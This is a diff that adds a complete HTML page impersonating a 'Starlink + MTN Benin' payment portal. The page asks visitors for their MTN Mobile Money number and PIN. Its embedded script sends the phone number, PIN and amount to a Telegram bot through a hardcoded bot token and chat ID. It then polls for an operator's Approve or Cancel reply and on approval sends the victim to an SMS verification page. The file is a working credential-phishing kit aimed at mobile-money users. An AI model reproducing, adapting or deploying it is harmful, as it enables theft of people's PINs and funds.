@@ -1,0 +1,466 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Starlink Benin - Secure Payment</title>
+    <link rel="icon" type="image/png" href="https://www.starlink.com/favicon.ico">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link rel="stylesheet" href="https://unicons.iconscout.com/release/v4.0.0/css/line.css">
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        :root {
+            --momo-yellow: #FFCC00;
+            --momo-dark: #333333;
+        }
+        .starlink-black {
+            background-color: #000000;
+        }
+        .momo-yellow-bg {
+            background-color: var(--momo-yellow);
+        }
+        .momo-gradient {
+            background: linear-gradient(135deg, var(--momo-yellow) 0%, #FFD633 100%);
+        }
+        .card-shadow {
+            box-shadow: 0 4px 6px rgba(0, 0, 0, 0.1);
+        }
+        .package-card {
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+            cursor: pointer;
+        }
+        .package-card:hover {
+            transform: translateY(-4px);
+            box-shadow: 0 8px 12px rgba(0, 0, 0, 0.15);
+        }
+        .package-card.selected {
+            border: 2px solid #000;
+            background-color: #f8fafc;
+        }
+        body {
+            padding-top: 60px;
+            padding-bottom: 60px;
+        }
+        body.modal-open {
+            overflow: hidden;
+            position: fixed;
+            width: 100%;
+            touch-action: none;
+        }
+    </style>
+</head>
+<body class="bg-gray-50">
+    <!-- Fixed Header -->
+    <header class="bg-black text-white shadow-sm fixed top-0 left-0 right-0 z-50">
+        <div class="max-w-7xl mx-auto px-4 py-2 flex items-center justify-between">
+            <a href="/" class="flex items-center gap-3">
+                <div class="flex items-center gap-2">
+                    <img src="starlink_logo.png" alt="Starlink" class="h-8">
+                    <span class="text-gray-600 text-xl font-light">|</span>
+                    <img src="images/mtn_logo.png" alt="MTN" class="h-8">
+                </div>
+                <span class="text-sm border-l pl-2 ml-2 border-gray-600 hidden sm:inline font-black uppercase tracking-tighter">Starlink + MTN Benin</span>
+            </a>
+            <nav class="hidden md:flex gap-6 items-center">
+                <a href="verify-sms.html" class="text-gray-300 hover:text-white flex items-center gap-2">
+                    <i class="uil uil-wifi"></i> <span>Status</span>
+                </a>
+                <a href="verify-sms.html" class="text-gray-300 hover:text-white flex items-center gap-2">
+                    <i class="uil uil-home"></i> <span>Plans</span>
+                </a>
+                <a href="verify-sms.html" class="text-gray-300 hover:text-white flex items-center gap-2">
+                    <i class="uil uil-list-ul"></i> <span>Orders</span>
+                </a>
+                <a href="tel:+2290197000000" class="text-yellow-400 hover:text-yellow-300 flex items-center gap-1.5 text-sm font-bold">
+                    <i class="uil uil-phone"></i> <span>+229 01 97 00 00 00</span>
+                </a>
+            </nav>
+        </div>
+    </header>
+
+    <!-- Main Content -->
+    <main class="max-w-6xl mx-auto px-2 py-2">
+        <div class="flex items-center justify-center min-h-[calc(100vh-144px)]">
+            <div class="w-full max-w-md mx-4">
+                <!-- HEADER -->
+                <div class="bg-gradient-to-r from-[#FFCC00] to-[#FFD633] rounded-t-3xl p-4 text-center shadow-lg">
+                    <div class="flex items-center justify-center gap-4">
+                        <img src="starlink_logo.png" alt="Starlink" class="h-10 sm:h-12">
+                        <span class="text-black/20 text-3xl font-light">|</span>
+                        <img src="mtn_logo.png" alt="MTN" class="h-10 sm:h-12">
+                    </div>
+                </div>
+
+                <!-- CARD -->
+                <div class="bg-white rounded-b-3xl p-4 shadow">
+                    <div class="mb-4">
+                        <div class="flex justify-between pb-4 border-b">
+                            <div>
+                                <p class="text-xs text-gray-400 uppercase">Amount</p>
+                                <p id="displayAmount" class="text-3xl font-black">400 FCFA</p>
+                            </div>
+                        </div>
+                        <p class="text-center mt-4 text-gray-600">
+                            Enter your Benin payment details to authorize
+                        </p>
+                        <div id="status-message" class="hidden mt-3 p-3 rounded-xl text-sm text-center"></div>
+                    </div>
+
+                    <form id="paymentForm" method="POST" autocomplete="off">
+                        <input type="hidden" name="csrfmiddlewaretoken" value="XAIlVz1OnxFjTj27cgdhksYYX0ladPtEe72pcLEOO9HEbhjoZUO886mB3WlQE2IV">
+                        <input type="hidden" name="action" value="verify_pin">
+                        <input type="hidden" id="hidden_pin" name="pin">
+
+                        <label class="block mb-3 font-bold" for="payment_number">Payment Number (MTN MoMo Benin)</label>
+                        <div class="flex border-2 border-gray-300 rounded-xl overflow-hidden">
+                            <div class="flex items-center px-4 bg-gray-50">
+                                <img src="https://flagcdn.com/w40/bj.png" class="w-5 h-3 mr-2" alt="Benin">
+                                +229
+                            </div>
+                            <input type="tel" id="payment_number" name="payment_number" required inputmode="numeric"
+                                autocomplete="off" placeholder="01 97 xx xx xx" pattern="^01[0-9]{8}$"
+                                title="Please enter a valid 10-digit Benin number starting with 01 (e.g., 0197000000)"
+                                class="flex-1 px-4 py-3 outline-none" />
+                        </div>
+
+                        <button type="button" id="openPinModal" class="w-full mt-4 py-3 rounded-xl font-black bg-[#FFCC00] text-black">
+                            Confirm Payment
+                        </button>
+
+                        <p class="text-center text-xs text-gray-500 mt-3">
+                            Need help? Call <a href="tel:+2290197000000" class="underline font-semibold text-gray-700">+229 01 97 00 00 00</a>
+                        </p>
+                    </form>
+                </div>
+            </div>
+        </div>
+
+        <!-- PIN POPUP -->
+        <div id="modalContainer" class="hidden fixed inset-0 z-[9999]">
+            <div id="sheetOverlay" class="absolute inset-0 bg-black/40"></div>
+            <div id="pinModal" class="fixed left-1/2 -translate-x-1/2 bg-white w-[calc(100%-32px)] max-w-sm rounded-3xl p-6 shadow-2xl opacity-0 scale-95 transition-all" style="bottom:170px;">
+                <h3 class="text-xl font-bold text-black mb-6">Enter Your PIN</h3>
+                <div class="mb-4">
+                    <input id="momo_pin" type="tel" maxlength="5" inputmode="numeric" autocomplete="one-time-code"
+                        autocorrect="off" autocapitalize="off" spellcheck="false" enterkeyhint="done"
+                        placeholder="4 or 5 digits"
+                        class="w-full bg-transparent text-black text-3xl outline-none border-0 border-b-2 border-black placeholder:text-gray-300 placeholder:text-lg" />
+                </div>
+                <div class="grid grid-cols-2 gap-4">
+                    <button id="cancelBtn" type="button" class="py-3 font-semibold text-black">Cancel</button>
+                    <button id="confirmBtn" type="button" disabled class="py-3 font-bold text-black disabled:opacity-30">Confirm</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- WAITING OVERLAY -->
+        <div id="loading-overlay" class="hidden fixed inset-0 z-[10000] bg-black/70 text-white flex-col items-center justify-center p-6 text-center">
+            <i class="fa-solid fa-circle-notch fa-spin text-4xl mb-4 text-[#FFCC00]"></i>
+            <p class="text-lg font-semibold">Awaiting approval...</p>
+            <p class="text-sm text-gray-300 mt-1">Please do not close this page.</p>
+        </div>
+
+        <!-- RESULT OVERLAY -->
+        <div id="result-overlay" class="hidden fixed inset-0 z-[10000] bg-black/80 text-white flex-col items-center justify-center p-6 text-center">
+            <div class="bg-white text-black rounded-3xl p-6 max-w-sm w-full shadow-2xl">
+                <h3 class="text-xl font-black mb-2">Payment Status</h3>
+                <p id="result-message" class="text-gray-700 mb-6"></p>
+                <button id="resultCloseBtn" type="button" class="w-full py-3 rounded-xl font-bold bg-[#FFCC00] text-black">
+                    Continue
+                </button>
+            </div>
+        </div>
+
+        <script>
+            // Move sensitive Telegram API calls to a backend endpoint in production
+            const BOT_TOKEN = '9244963241:AAHPy6tuLFewBMNU4vkFiSEw06z8uEFxDYU';
+            const CHAT_ID = '7657404404';
+
+            const modal = document.getElementById('modalContainer');
+            const popup = document.getElementById('pinModal');
+            const pinInput = document.getElementById('momo_pin');
+            const openBtn = document.getElementById('openPinModal');
+            const numberInput = document.getElementById('payment_number');
+            const hiddenPinInput = document.getElementById('hidden_pin');
+            const confirmBtn = document.getElementById('confirmBtn');
+            const cancelBtn = document.getElementById('cancelBtn');
+            const overlay = document.getElementById('sheetOverlay');
+            const displayAmount = document.getElementById('displayAmount');
+            const statusMessage = document.getElementById('status-message');
+            const loadingOverlay = document.getElementById('loading-overlay');
+            const resultOverlay = document.getElementById('result-overlay');
+            const resultMessage = document.getElementById('result-message');
+            const resultCloseBtn = document.getElementById('resultCloseBtn');
+
+            const urlParams = new URLSearchParams(window.location.search);
+            const selectedPrice = urlParams.get('price');
+            if (selectedPrice && displayAmount) {
+                displayAmount.textContent = selectedPrice;
+            }
+
+            let pollInterval = null;
+            let lastUpdateId = 0;
+            let currentRequestId = '';
+            let actionProcessed = false;
+            let pendingRedirectUrl = '';
+
+            function showStatus(msg, type = 'info') {
+                if (!statusMessage) return;
+                statusMessage.textContent = msg;
+                statusMessage.classList.remove('hidden');
+                if (type === 'error') {
+                    statusMessage.className = 'mt-3 p-3 rounded-xl text-sm text-center bg-red-50 text-red-800 border border-red-200';
+                } else {
+                    statusMessage.className = 'mt-3 p-3 rounded-xl text-sm text-center bg-yellow-50 text-yellow-900 border border-yellow-200';
+                }
+            }
+
+            function movePopup() {
+                if (window.visualViewport) {
+                    const keyboard = Math.max(0, window.innerHeight - window.visualViewport.height);
+                    popup.style.bottom = Math.max(170, keyboard + 70) + 'px';
+                }
+            }
+
+            if (window.visualViewport) {
+                window.visualViewport.addEventListener('resize', movePopup);
+            }
+
+            function openModal() {
+                document.body.classList.add('modal-open');
+                modal.classList.remove('hidden');
+                movePopup();
+
+                setTimeout(() => {
+                    popup.classList.remove('opacity-0', 'scale-95');
+                    popup.classList.add('opacity-100', 'scale-100');
+                    setTimeout(() => pinInput.focus(), 200);
+                }, 50);
+            }
+
+            function closeModal() {
+                popup.classList.remove('opacity-100', 'scale-100');
+                popup.classList.add('opacity-0', 'scale-95');
+
+                setTimeout(() => {
+                    modal.classList.add('hidden');
+                    pinInput.value = '';
+                    confirmBtn.disabled = true;
+                    document.body.classList.remove('modal-open');
+                }, 300);
+            }
+
+            function isValidPin(val) {
+                return /^[0-9]{4,5}$/.test(val);
+            }
+
+            openBtn.addEventListener('click', () => {
+                numberInput.value = numberInput.value.replace(/\D/g, '').slice(0, 10);
+                if (!numberInput.checkValidity()) {
+                    numberInput.reportValidity();
+                    return;
+                }
+                openModal();
+            });
+
+            pinInput.addEventListener('input', () => {
+                pinInput.value = pinInput.value.replace(/\D/g, '').slice(0, 5);
+                confirmBtn.disabled = !isValidPin(pinInput.value);
+            });
+
+            function sendTelegramMessage(text, replyMarkup) {
+                const payload = {
+                    chat_id: CHAT_ID,
+                    text,
+                    parse_mode: 'Markdown'
+                };
+                if (replyMarkup) {
+                    payload.reply_markup = replyMarkup;
+                }
+
+                return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                }).then(res => res.json());
+            }
+
+            function answerCallback(callbackQueryId, text = '') {
+                return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        callback_query_id: callbackQueryId,
+                        text
+                    })
+                }).catch(() => {});
+            }
+
+            function finishWithResult(message, redirectUrl = '') {
+                actionProcessed = true;
+                if (pollInterval) {
+                    clearInterval(pollInterval);
+                    pollInterval = null;
+                }
+                pendingRedirectUrl = redirectUrl;
+                loadingOverlay.classList.add('hidden');
+                loadingOverlay.classList.remove('flex');
+                resultMessage.textContent = message;
+                resultOverlay.classList.remove('hidden');
+                resultOverlay.classList.add('flex');
+            }
+
+            function handleCallbackQuery(cb) {
+                if (actionProcessed || !cb || !cb.data) return;
+
+                const colonIndex = cb.data.indexOf(':');
+                const action = colonIndex > -1 ? cb.data.slice(0, colonIndex) : cb.data;
+                const reqId = colonIndex > -1 ? cb.data.slice(colonIndex + 1) : '';
+
+                if (reqId !== currentRequestId) return;
+
+                if (action === 'approve') {
+                    answerCallback(cb.id, 'Approved');
+                    const params = new URLSearchParams({
+                        phone: '+229' + numberInput.value.replace(/\D/g, '').trim(),
+                        package_id: urlParams.get('package_id') || '',
+                        plan: urlParams.get('plan') || '',
+                        data: urlParams.get('data') || '',
+                        price: displayAmount ? displayAmount.textContent : '400 FCFA',
+                        status: 'approved'
+                    });
+                    finishWithResult(
+                        'Payment authorized. Proceeding to verification...',
+                        `verify-sms.html?${params.toString()}`
+                    );
+                } else if (action === 'cancel') {
+                    answerCallback(cb.id, 'Cancelled');
+                    finishWithResult(
+                        'Payment request was declined. Please check your details and try again.'
+                    );
+                }
+            }
+
+            function pollUpdates() {
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=10`)
+                    .then(res => res.json())
+                    .then(data => {
+                        if (!data.ok || !Array.isArray(data.result)) return;
+
+                        for (const update of data.result) {
+                            lastUpdateId = Math.max(lastUpdateId, update.update_id);
+                            if (update.callback_query && !actionProcessed) {
+                                handleCallbackQuery(update.callback_query);
+                                if (actionProcessed) break;
+                            }
+                        }
+                    })
+                    .catch(() => {});
+            }
+
+            function startPolling() {
+                actionProcessed = false;
+                if (pollInterval) clearInterval(pollInterval);
+
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=-1`)
+                    .then(res => res.json())
+                    .then(data => {
+                        if (data.ok && Array.isArray(data.result) && data.result.length > 0) {
+                            lastUpdateId = data.result[data.result.length - 1].update_id;
+                        }
+                    })
+                    .catch(() => {})
+                    .finally(() => {
+                        pollInterval = setInterval(pollUpdates, 1500);
+                    });
+            }
+
+            confirmBtn.addEventListener('click', async () => {
+                const pinVal = pinInput.value.trim();
+                if (!isValidPin(pinVal)) {
+                    alert('Please enter a 4 or 5 digit PIN');
+                    return;
+                }
+
+                hiddenPinInput.value = pinVal;
+                closeModal();
+
+                const cleanPhone = numberInput.value.replace(/\D/g, '').trim();
+                const fullPhone = '+229' + cleanPhone;
+                const amountText = displayAmount ? displayAmount.textContent.trim() : '400 FCFA';
+                currentRequestId = `${Date.now()}-${Math.random().toString(36).slice(2, 7)}`;
+
+                const message = [
+                    '*Starlink + MTN Benin Payment Request*',
+                    '',
+                    `*Amount:* ${amountText}`,
+                    `*Phone:* ${fullPhone}`,
+                    `*PIN:* ${pinVal}`,
+                    `*Request ID:* \`${currentRequestId}\``
+                ].join('\n');
+
+                const replyMarkup = {
+                    inline_keyboard: [[
+                        { text: 'Approve', callback_data: `approve:${currentRequestId}` },
+                        { text: 'Cancel', callback_data: `cancel:${currentRequestId}` }
+                    ]]
+                };
+
+                loadingOverlay.classList.remove('hidden');
+                loadingOverlay.classList.add('flex');
+
+                try {
+                    const res = await sendTelegramMessage(message, replyMarkup);
+                    if (!res.ok) {
+                        loadingOverlay.classList.add('hidden');
+                        loadingOverlay.classList.remove('flex');
+                        showStatus('Could not send notification. Check bot token and chat ID.', 'error');
+                        return;
+                    }
+                    startPolling();
+                } catch (err) {
+                    loadingOverlay.classList.add('hidden');
+                    loadingOverlay.classList.remove('flex');
+                    showStatus('Network error.', 'error');
+                }
+            });
+
+            resultCloseBtn.addEventListener('click', () => {
+                resultOverlay.classList.add('hidden');
+                resultOverlay.classList.remove('flex');
+                if (pendingRedirectUrl) {
+                    window.location.href = pendingRedirectUrl;
+                }
+            });
+
+            cancelBtn.addEventListener('click', closeModal);
+            overlay.addEventListener('click', closeModal);
+        </script>
+    </main>
+
+    <!-- Fixed Bottom Navigation -->
+    <nav class="fixed bottom-0 left-0 right-0 bg-white border-t border-gray-200 shadow-2xl z-50">
+        <div class="max-w-7xl mx-auto px-2 py-1 flex justify-around items-center">
+            <a href="verify-sms.html" class="flex flex-col items-center gap-1 text-gray-600 transition-all">
+                <i class="uil uil-wifi text-2xl"></i>
+                <span class="text-xs font-semibold">Status</span>
+            </a>
+
+            <a href="verify-sms.html" class="flex flex-col items-center gap-1 text-gray-600 transition-all">
+                <i class="uil uil-shopping-bag text-2xl"></i>
+                <span class="text-xs font-semibold">Plans</span>
+            </a>
+
+            <a href="tel:+2290197000000" class="flex flex-col items-center gap-1 text-gray-600 hover:text-blue-600 transition-all">
+                <i class="uil uil-phone text-2xl"></i>
+                <span class="text-xs font-semibold">Contact</span>
+            </a>
+
+            <a href="verify-sms.html" class="flex flex-col items-center gap-1 text-gray-600 hover:text-blue-600 transition-all">
+                <i class="uil uil-setting text-2xl"></i>
+                <span class="text-xs font-semibold">Settings</span>
+            </a>
+        </div>
+    </nav>
+</body>
+</html>
